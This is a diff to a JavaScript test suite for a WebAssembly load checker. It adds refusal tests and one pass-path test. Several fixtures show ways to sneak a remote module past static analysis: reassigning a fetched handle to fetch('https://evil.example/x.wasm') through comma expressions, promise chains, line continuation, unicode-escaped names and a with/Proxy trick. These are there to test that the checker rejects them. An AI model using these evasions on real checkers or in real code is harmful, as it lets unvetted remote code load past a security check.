@@ -277,13 +277,54 @@ describe('WC refusals', () => {
     await fails(fixture({ files: { 'lib.js': Buffer.from('export const a = 1;\0eval("1");\n') } }), 'lib.js: UTF-16 or a NUL byte');
   });
 
-  test('WC-47 a Worker script fetches from its own folder, not the page\'s', async () => {
+  test('WC-47 a module a Worker imports fetches from the Worker\'s folder too', async () => {
+    // Passes against the code before 95b1524 (bases: the module's folder and the page's only): w/x.wasm is missing.
+    const s = "const { instance } = await WebAssembly.instantiateStreaming(fetch('x.wasm'), {});\nexport default instance;\n";
+    await fails(fixture({
+      files: { 'main.js': "new Worker(new URL('w/k.js', import.meta.url), { type: 'module' });\n", 'w/k.js': "import '../lib/s.js';\n",
+        'lib/s.js': s, 'lib/x.wasm': WASM },
+      built: { 'x.wasm': WASM, 'lib/x.wasm': WASM },
+    }), 'R3 lib/s.js:1:');
+    // Guard: a Worker script's own folder is a base.
     const worker = "self.onmessage = () => {};\nconst response = await fetch('engine/x.wasm');\nawait WebAssembly.instantiateStreaming(response, {});\n";
     const client = "export const w = new Worker(new URL('worker.js', import.meta.url));\n";
     await fails(fixture({
       files: { 'main.js': "import { w } from './engine/client.js';\n", 'x.wasm': null, 'engine/x.wasm': WASM, 'engine/client.js': client, 'engine/worker.js': worker },
       built: { 'engine/x.wasm': WASM },
     }), 'R3 engine/worker.js:3:');
+  });
+
+  test('WC-49 R3: a resolved name counts only as the whole first argument of a loader call', async () => {
+    const top = "let r = fetch('x.wasm');\n";
+    for (const js of [
+      "WebAssembly.compileStreaming(WebAssembly.compileStreaming(r, r = fetch('https://evil.example/x.wasm')));\nconst { instance } = await WebAssembly.instantiateStreaming(r, {});\n",
+      "await WebAssembly.instantiateStreaming((r = fetch('https://evil.example/x.wasm'), r), {});\n",
+      "await WebAssembly.instantiateStreaming(r.then(() => (r = fetch('https://evil.example/x.wasm'))), {});\nawait WebAssembly.instantiateStreaming(r, {});\n",
+    ]) {
+      await fails(fixture({ files: { 'main.js': top + js } }), 'R3 main.js:');
+    }
+  });
+
+  test('WC-50 R3: a next line that does not clearly start a statement continues the initializer', async () => {
+    for (const op of ['!=', '!==', '!']) {
+      const js = `const r = fetch('x.wasm')\n  ${op} null && fetch('https://evil.example/x.wasm')\nawait WebAssembly.instantiateStreaming(r)\n`;
+      await fails(fixture({ files: { 'main.js': js } }), 'R3 main.js:3:');
+    }
+    const inst = "const r = fetch('x.wasm')\n  instanceof Object && fetch('https://evil.example/x.wasm')\nawait WebAssembly.instantiateStreaming(r)\n";
+    await fails(fixture({ files: { 'main.js': inst } }), 'R3 main.js:3:');
+  });
+
+  test('WC-51 R3: a resolved name written with a unicode escape elsewhere', async () => {
+    for (const esc of ['\\u0072', '\\u{72}']) {
+      const js = `let r = fetch('x.wasm');\n${esc} = fetch('https://evil.example/x.wasm');\nconst { instance } = await WebAssembly.instantiateStreaming(r, {});\n`;
+      await fails(fixture({ files: { 'main.js': js } }), 'R3 main.js:3:');
+    }
+  });
+
+  test('WC-52 a with statement', async () => {
+    const js = "const r = fetch('x.wasm');\nwith (new Proxy({}, {has: (t,k) => k.length === 1, get: () => fetch('https://evil.example/x.wasm')})) { WebAssembly.instantiateStreaming(r, {}) }\n";
+    await fails(fixture({ files: { 'main.js': js } }), 'main.js:2: a with statement');
+    await fails(fixture({ files: { 'lib.js': 'with(o) x();\n' } }), 'lib.js:1: a with statement');
   });
 
   test('WC-48 a script both a page and a Worker load fetches from the Worker\'s folder too', async () => {
@@ -399,6 +440,13 @@ describe('WC pass paths', () => {
     assert.equal(lastLine(r.stdout), `WASM-CHECK PASS ${ID}@${V} sha256 ${sha(f.bytes)}`);
     assert.match(r.stdout, /engine\/worker\.js:10: instantiateStreaming, reads `engine\/dogma\.wasm`/);
     assert.match(r.stdout, /engine\/client\.js:3: a Worker from a URL that is not a literal/);
+  });
+
+  test('WC-36 a resolved name as the X of X.arrayBuffer() that is the whole first argument', async () => {
+    const js = "const r = fetch('x.wasm');\nconst { instance } = await WebAssembly.instantiate(await (await r).arrayBuffer(), {});\nexport default instance;\n";
+    const r = await check(fixture({ files: { 'main.js': js } }));
+    assert.equal(r.code, 0, r.stdout + r.stderr);
+    assert.match(r.stdout, /main\.js:2: instantiate, reads `x\.wasm`/);
   });
 
   test('WC-35 a literal Worker target resolves its fetches from its own folder', async () => {
